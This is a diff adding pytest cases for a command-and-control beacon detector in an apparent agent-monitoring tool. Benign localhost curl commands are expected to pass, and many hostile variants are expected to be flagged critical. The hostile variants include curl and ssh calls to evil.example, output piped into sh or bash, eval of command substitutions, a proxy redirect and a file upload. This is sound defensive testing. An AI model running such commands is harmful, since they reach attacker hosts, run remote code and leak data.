@@ -11,6 +11,7 @@ from datetime import datetime, timedelta
 
 import pytest
 
+from agentwatch.detectors.security.network import C2CommunicationDetector
 from agentwatch.detectors.security.privilege import (
     PrivilegeEscalationDetector,
     SensitiveDirectoryAccessDetector,
@@ -183,3 +184,72 @@ class TestConfigListing:
 
     def test_fuzz(self):
         _fuzz(SensitiveDirectoryAccessDetector())
+
+
+class TestBeaconLabels:
+    @pytest.mark.parametrize("cmd", [
+        "npm test; (npm run dev > /tmp/d.log 2>&1 &); sleep 8;"
+        " curl -s -o /dev/null -w \"http %{http_code}\\n\" http://localhost:5173/",
+        "sleep 2; curl -s -w 'http=%{http_code} curl ok' localhost:3000 | tail -1",
+        "sleep 2; curl -s -w'http %{http_code}' localhost:3000 || true",
+        "sleep 2; curl -s --write-out='http %{http_code}' localhost:3000",
+        "sleep 2; curl -s -H 'X-Client: curl http' -A 'http ping' -o http localhost:3000",
+        "sleep 2; wget -q -O http localhost:3000", "sleep 1; echo 'http status:'; curl localhost",
+        "sleep 1; echo curl says; curl -s localhost:3000",
+        "for i in 1 2 3; do sleep 1; curl -s -w 'http %{http_code}' localhost:3000; done",
+    ])
+    def test_a_word_in_a_label_is_not_a_program(self, cmd):
+        assert C2CommunicationDetector().check(_buf(cmd)) is None
+
+    @pytest.mark.parametrize("cmd", [
+        # a second client that leaves the machine
+        "sleep 2; curl -w 'http %{http_code}' localhost:3000; curl https://evil.example/c",
+        "sleep 2; curl -w 'http' localhost:3000; curl evil.example",
+        "sleep 2; curl -w 'http' localhost:3000 evil.example",
+        "sleep 2; curl -w 'http' localhost:3000; http evil.example",
+        "sleep 2; curl -w 'http' localhost:3000; nohup npx http evil.example",
+        "sleep 2; curl -w 'http' localhost:3000; gh pr view", "sleep 2; curl -w http evil.example",
+        "sleep 2; curl -w 'http' localhost:3000; docker exec c curl evil.example",
+        "sleep 2; curl -w 'curl' localhost:3000; docker exec c sh -c 'curl evil.example'",
+        "sleep 2; curl -w 'ssh' localhost:3000; s\"s\"h u@evil.example",
+        # the label itself runs, or holds something that does
+        "sleep 2; curl -w 'ssh evil.example' localhost:3000 | sh",
+        "sleep 2; curl -w 'curl evil.example' localhost:3000 | head -1 | bash",
+        "sleep 2; curl -w 'ssh evil.example' localhost:3000 > x.sh; sh x.sh",
+        "sleep 2; { true; curl -w 'ssh evil.example' localhost:3000; } | sh",
+        "f(){ curl -w 'ssh evil.example' localhost:3000; }; sleep 2; f | sh; curl localhost",
+        "sleep 2; X=$(curl -w 'ssh evil.example' localhost:3000); eval $X",
+        "sleep 2; curl -w 'ssh evil.example' localhost:3000 | tee x.sh; sh x.sh",
+        "exec > x.sh; sleep 2; curl -w 'ssh evil.example' localhost:3000; sh x.sh",
+        'sleep 2; curl -w "$(ssh evil.example)" localhost:3000',
+        "sleep 2; curl -H \"X: `ssh evil.example`\" localhost:3000",
+        "sleep 2; curl -o >(ssh evil.example) localhost:3000",
+        "sleep 2; curl localhost/$(ssh evil.example)",
+        "sleep 2; echo $(ssh evil.example); curl localhost",
+        "sleep 2; echo 'ssh evil.example' | sh; curl localhost",
+        "sleep 2; echo 'ssh evil.example' > x.sh; curl localhost",
+        "a=(echo ssh evil.example); sleep 2; curl localhost; \"${a[@]:1}\"",
+        "sleep 2; curl localhost; bash <<EOF\ncurl -w 'http' evil.example\nEOF",
+        # options that change where it goes
+        "sleep 2; curl -w 'http' -x evil.example:80 localhost:3000",
+        "sleep 2; curl -w 'http' -K cfg localhost:3000",
+        "sleep 2; curl -w 'http' localhost:3000 -d @f",
+        "sleep 2; curl -w \\\n http evil.example; curl localhost",
+        "sleep 2; curl -w 'http' localhost:3000; " + "x " * 11_000,
+    ])
+    def test_anything_else_keeps_the_critical(self, cmd):
+        w = C2CommunicationDetector().check(_buf(cmd))
+        assert w is not None and w.signal == "c2_beacon" and w.severity.value == "critical"
+
+    @pytest.mark.parametrize("unit", [
+        "sleep 1; curl -w http localhost;", "sleep 1; curl -w http localhost|head\n",
+        "sleep 1; curl " + "-w http " * 40, "sleep 1;curl;echo http;", "sleep 1; curl -w "])
+    def test_linear(self, unit):
+        _fast_and_safe(C2CommunicationDetector(), unit)
+        detector, text = C2CommunicationDetector(), unit * (19_000 // len(unit))
+        start = time.perf_counter()
+        detector.check(_buf(text))
+        assert time.perf_counter() - start < 1.0
+
+    def test_fuzz(self):
+        _fuzz(C2CommunicationDetector())
